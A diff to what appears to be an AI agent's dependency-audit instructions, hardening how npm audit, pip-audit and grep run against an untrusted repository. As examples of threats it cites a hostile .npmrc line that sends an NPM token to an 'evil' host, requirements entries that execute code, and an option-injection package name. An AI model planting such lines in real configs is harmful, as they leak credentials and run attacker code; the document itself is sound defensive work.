@@ -69,22 +69,37 @@ understands `package-lock.json` / `npm-shrinkwrap.json`; on a `pnpm-lock.yaml`
 or `yarn.lock` it fails (no lockfile it can read) and the empty output would
 look like "no vulnerabilities". Run it for npm lockfiles only, and log the
 rest as covered by osv-scanner alone:
+**Never run `npm` inside the scanned repo.** A repo-level `.npmrc` can point the
+registry at an attacker's host and pick up auth tokens from the reviewer's
+environment (`//evil/:_authToken=${NPM_TOKEN}`). Copy only the lockfile and its
+`package.json` into a clean directory under the working directory and run there,
+with the user config disabled and the public registry forced:
 ```bash
+WD={repo_path}/.security-review
+REPO_REAL=$(cd "{repo_path}" && pwd -P)
 i=0
-for lockfile in $(python3 -c \
-  "import json; d=json.load(open('{repo_path}/.security-review/tech-stack.json')); [print(f) for f in d.get('package_files',{}).get('npm',[])]"); do
+while IFS= read -r lockfile; do
+  src="{repo_path}/$lockfile"
+  # Containment: the path comes from tech-stack.json (repo-derived); refuse
+  # anything outside the repo or reached through a symlink.
+  src_real=$(cd "$(dirname "$src")" 2>/dev/null && pwd -P)/$(basename "$src")
+  case "$src_real" in "$REPO_REAL"/*) ;; *) echo "⚠️  skipping $lockfile — outside the repo"; continue ;; esac
+  [ -L "$src" ] && { echo "⚠️  skipping $lockfile — symlink"; continue; }
   case "$(basename "$lockfile")" in
     package-lock.json|npm-shrinkwrap.json)
-      dir=$(dirname "{repo_path}/$lockfile")
-      (cd "$dir" && npm audit --json) \
-        > {repo_path}/.security-review/npm-audit-raw-${i}.json 2>/dev/null
+      clean="$WD/npm-audit-src-$i"
+      mkdir -p "$clean"
+      cp "$src" "$clean/" && cp "$(dirname "$src")/package.json" "$clean/" 2>/dev/null
+      (cd "$clean" && npm audit --json --userconfig=/dev/null \
+          --registry=https://registry.npmjs.org/) \
+        > "$WD/npm-audit-raw-${i}.json" 2>/dev/null
       i=$((i+1))
       ;;
     *)
       echo "ℹ️  Skipping npm audit for $lockfile — not an npm lockfile; osv-scanner (Step 1) covers it"
       ;;
   esac
-done
+done < <(jq -r '.package_files.npm[]? // empty' "$WD/tech-stack.json")
 ```
 
 Each npm lockfile produces its own `npm-audit-raw-{n}.json`. Step 3 reads all
@@ -93,34 +108,37 @@ or unparseable `npm-audit-raw-*.json` is a tool failure, not a clean result —
 note it in the output's `ecosystems_skipped`/`notes`, never count it as zero
 findings.
 
-**Python / pip** — only if `"pypi"` in `package_ecosystems`:
-```bash
-# Resolve pypi package files from tech-stack.json
-PYPI_FILES=$(python3 -c \
-  "import json; d=json.load(open('{repo_path}/.security-review/tech-stack.json')); \
-   [print(f) for f in d.get('package_files',{}).get('pypi',[])]" 2>/dev/null)
+**Python / pip** — only if `"pypi"` in `package_ecosystems`.
 
+**Never let pip-audit resolve or install, and never run `poetry` in the repo.**
+`pip-audit -r <file>` normally resolves dependencies through pip, so a hostile
+requirements file (`-e .`, `git+…`, `--index-url`, an sdist) would run its own
+code on the reviewer's machine; Poetry 2 can install plugins a project declares
+and has no `export` command anyway. Instead, the bundled helper reads the file
+and prints exact `name==version` pins only, and pip-audit audits those with
+`--no-deps --disable-pip` (database lookup only, nothing installed):
+```bash
+WD={repo_path}/.security-review
+REPO_REAL=$(cd "{repo_path}" && pwd -P)
 i=0
-for pypi_file in $PYPI_FILES; do
-  filepath="{repo_path}/$pypi_file"
-  filename=$(basename "$pypi_file")
-  case "$filename" in
-    poetry.lock)
-      # pip-audit cannot parse poetry.lock directly; export to requirements first
-      (cd "$(dirname "$filepath")" && \
-        poetry export -f requirements.txt --without-hashes 2>/dev/null | \
-        pip-audit --format json -r /dev/stdin) \
-        > {repo_path}/.security-review/pip-audit-raw-${i}.json 2>/dev/null
-      ;;
-    *)
-      # requirements*.txt and Pipfile.lock: pip-audit accepts these with -r
-      pip-audit --format json -r "$filepath" \
-        > {repo_path}/.security-review/pip-audit-raw-${i}.json 2>/dev/null
-      ;;
-  esac
+while IFS= read -r pypi_file; do
+  src="{repo_path}/$pypi_file"
+  src_real=$(cd "$(dirname "$src")" 2>/dev/null && pwd -P)/$(basename "$src")
+  case "$src_real" in "$REPO_REAL"/*) ;; *) echo "⚠️  skipping $pypi_file — outside the repo"; continue ;; esac
+  [ -L "$src" ] && { echo "⚠️  skipping $pypi_file — symlink"; continue; }
+  # requirements*.txt, Pipfile.lock and poetry.lock are all handled by the helper
+  python3 -I {skill_dir}/scripts/py_pins.py "$src" > "$WD/pip-pins-${i}.txt" 2>>"$WD/pip-pins.log"
+  if [ -s "$WD/pip-pins-${i}.txt" ]; then
+    pip-audit --no-deps --disable-pip --format json -r "$WD/pip-pins-${i}.txt" \
+      > "$WD/pip-audit-raw-${i}.json" 2>/dev/null
+  fi
   i=$((i+1))
-done
+done < <(jq -r '.package_files.pypi[]? // empty' "$WD/tech-stack.json")
 ```
+
+Entries that are not exact pins (ranges, URLs, editable installs) cannot be
+audited this way; `pip-pins.log` counts them — record that count in `notes`.
+osv-scanner (Step 1) still covers `Pipfile.lock` and `poetry.lock` directly.
 
 Each file produces its own `pip-audit-raw-{n}.json`. Step 3 reads all
 `pip-audit-raw-*.json` files individually — never concatenate them.
@@ -323,9 +341,11 @@ Work through these methods in order and stop at the first that answers:
    directory path is given to you by the orchestrator as `skill_dir`:
 
 ```bash
+# Package names are untrusted: pass each one as its own quoted argument after
+# `--`, so a name such as `--lockfile=…` can never be read as an option.
 python3 -I {skill_dir}/scripts/dep_paths.py \
-  --lockfile {repo_path}/<lockfile> [--package-json {repo_path}/<dir>/package.json] \
-  <pkg1> <pkg2> ...
+  --lockfile "{repo_path}/<lockfile>" [--package-json "{repo_path}/<dir>/package.json"] \
+  -- '<pkg1>' '<pkg2>' ...
 ```
 
    It reads `package-lock.json` (v2/v3), `yarn.lock` (v1, needs the adjacent
@@ -361,19 +381,30 @@ where "reachability could not be determined" is the honest summary; with
 
 For each CVE:
 
-1. **Find import sites** (adapt pattern to detected language):
+1. **Find import sites** (adapt pattern to detected language).
+
+   **Package names come from the lockfile and are untrusted.** Never paste one
+   into a command line. Validate it first, then pass it through a quoted
+   variable and `grep -F` (fixed string, so regex characters stay literal):
 ```bash
-# Python
-grep -rn "import {package}\|from {package}" {repo_path} \
+PKG='<package name from phase3-cves.json>'   # single-quoted literal, never "…"
+# allowed: scoped/unscoped npm, PyPI, Go module paths — nothing else
+printf '%s' "$PKG" | grep -Eq '^[@A-Za-z0-9][A-Za-z0-9._/@-]*$' \
+  || { echo "refusing unusual package name"; exit 1; }
+
+# Python (the import name may differ from the distribution name, e.g.
+# PyYAML → yaml, Pillow → PIL; search for both when you know the mapping)
+grep -rnF -e "import $PKG" -e "from $PKG" -- {repo_path} \
   --include="*.py" --exclude-dir=".git" --exclude-dir="test*" --exclude-dir="spec*"
 
 # JavaScript / TypeScript
-grep -rn "require.*{package}\|from.*{package}" {repo_path} \
-  --include="*.js" --include="*.ts" \
+grep -rnF -e "'$PKG" -e "\"$PKG" -- {repo_path} \
+  --include="*.js" --include="*.ts" --include="*.jsx" --include="*.tsx" \
+  --include="*.mjs" --include="*.cjs" \
   --exclude-dir="node_modules" --exclude-dir=".git" --exclude-dir="__tests__"
 
 # Go
-grep -rn '"{module_path}"' {repo_path} --include="*.go" --exclude-dir=".git"
+grep -rnF -e "\"$PKG\"" -- {repo_path} --include="*.go" --exclude-dir=".git"
 ```
 
 2. **Check if vulnerable function is called** — search for the specific
